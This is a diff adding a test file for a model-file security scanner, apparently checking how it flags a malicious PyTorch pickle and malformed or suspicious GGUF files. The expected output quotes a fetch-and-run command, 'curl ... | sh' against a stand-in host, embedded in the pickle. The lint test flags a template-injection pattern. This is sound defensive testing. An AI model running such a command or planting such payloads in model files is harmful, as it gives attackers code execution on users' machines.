@@ -1,0 +1,65 @@
+# The model agent tools through kraftwerk-server's one-shot --tool.
+# RUN: rm -rf %t && %python %S/../Inputs/ml/make-models.py %t && %python %S/../Inputs/ml/make-gguf.py %t
+# RUN: kraftwerk-server %t/model-evil.pt --tool=model_info | FileCheck %s --check-prefix=INFO
+# RUN: kraftwerk-server %t/model-evil.pt --tool=pickle_calls --tool-args='{"pickle":"1"}' | FileCheck %s --check-prefix=CALLS
+# RUN: kraftwerk-server %t/model-evil.pt --tool=pickle_disasm --tool-args='{"from_offset":480,"max_lines":2}' | FileCheck %s --check-prefix=DIS
+# RUN: kraftwerk-server %t/model-evil.pt --tool=pickle_eval | FileCheck %s --check-prefix=EVAL
+# RUN: not kraftwerk-server %t/model-evil.pt --tool=gguf_tensors | FileCheck %s --check-prefix=NOGGUF
+# RUN: kraftwerk-server %t/good.gguf --tool=gguf_validate | FileCheck %s --check-prefix=VALID
+# RUN: kraftwerk-server %t/overlap.gguf --tool=gguf_validate | FileCheck %s --check-prefix=OVERLAP
+# RUN: kraftwerk-server %t/good.gguf --tool=gguf_metadata --tool-args='{"filter":"token_id"}' | FileCheck %s --check-prefix=META
+# RUN: kraftwerk-server %t/good.gguf --tool=gguf_tensors --tool-args='{"filter":"output"}' | FileCheck %s --check-prefix=TENS
+# RUN: kraftwerk-server %t/good.gguf --tool=gguf_structure | FileCheck %s --check-prefix=STRUCT
+# RUN: kraftwerk-server %t/tokens.gguf --tool=gguf_tokenizer | FileCheck %s --check-prefix=TOK
+# RUN: kraftwerk-server %t/good.gguf --tool=template_text --tool-args='{"name":"tool_use"}' | FileCheck %s --check-prefix=TEXT
+# RUN: kraftwerk-server %t/template-pieces.gguf --tool=template_lint | FileCheck %s --check-prefix=LINT
+# RUN: kraftwerk-server %t/template-attr.gguf --tool=template_ast | FileCheck %s --check-prefix=AST
+# RUN: not kraftwerk-server %t/good.gguf --tool=template_text --tool-args='{"name":"nope"}' | FileCheck %s --check-prefix=NOTPL
+# RUN: kraftwerk-server %t/good.gguf --tool=hexdump --tool-args='{"offset":0,"length":16}' | FileCheck %s --check-prefix=HEX
+
+# INFO: format: PyTorch zip
+# INFO: verdict: dangerous
+# INFO: weights_only: rejects (posix.system at 0x1a2)
+
+# CALLS: archive/data.pkl:
+# CALLS-NEXT: dangerous posix.system called 1x at 0x1e1
+# CALLS-NEXT: args ('curl -s http://example.invalid/a | sh',)
+
+# DIS: # archive/data.pkl
+# DIS-NEXT: 000001e1 10 ! REDUCE
+# DIS-NEXT: 000001e2 10 BINPUT 37
+# DIS-NEXT: [2 more lines; continue with from_offset]
+
+# EVAL: # archive/data.pkl
+# EVAL: posix.system('curl -s http://example.invalid/a | sh')
+
+# NOGGUF: error: not a GGUF file (format: PyTorch zip)
+
+# VALID: no findings: GGUF v3, 15 keys, 19 tensors, all consistent
+
+# OVERLAP: error: tensor 'token_embd.weight' overlaps tensor 'blk.0.attn_norm.weight'
+
+# META: tokenizer.ggml.bos_token_id (u32) = 1
+# META: tokenizer.ggml.eos_token_id (u32) = 2
+
+# TENS: output_norm.weight
+# TENS: output.weight [64, 100] Q8_0
+
+# STRUCT: layers: 2
+
+# TOK: suspicious tokens: 4
+
+# TEXT: {% set ns = namespace(found=false) %}
+
+# LINT: # template default
+# LINT: verdict: dangerous
+# LINT: dunder name built from pieces: __class__
+
+# AST: Output
+# AST-NEXT: Filter attr
+# AST-NEXT: Name messages
+# AST-NEXT: Str 'items'
+
+# NOTPL: error: no template nope (templates: default, tool_use)
+
+# HEX: 00000000 47 47 55 46 03 00 00 00 13 00 00 00 00 00 00 00 GGUF............
